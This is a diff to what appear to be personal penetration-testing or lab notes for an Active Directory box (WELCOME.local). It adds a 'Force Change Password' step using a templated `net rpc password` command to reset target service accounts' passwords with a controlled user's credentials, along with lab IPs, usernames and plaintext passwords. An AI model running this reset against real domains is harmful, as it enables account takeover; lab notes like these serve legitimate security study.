@@ -85,10 +85,22 @@ PASS='Welcome2025!@'
 
 ![](assets/Pasted%20image%2020261228204402.png)
 
+#### Force Change Password
 
-net rpc password "TargetUser" "newP@ssword2022" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"
-
+```
 net rpc password "$TUSER" "newP@ssword2022" -U "$DOMAIN"/"$USER"%"$PASS" -S "$DOMAIN$"
+```
+
+#### same attack mechod
+![](assets/Pasted%20image%2020261228205623.png)
+
+DOMAIN=WELCOME.local
+IP=10.0.30.53
+USER=l.park
+PASS='newP@ssword2022'
+TUSER=svc_ca
+TUSER=svc_web
+
 ## Initial Access 
 ## Privilege Escalation 
 ## Post Exploitation 
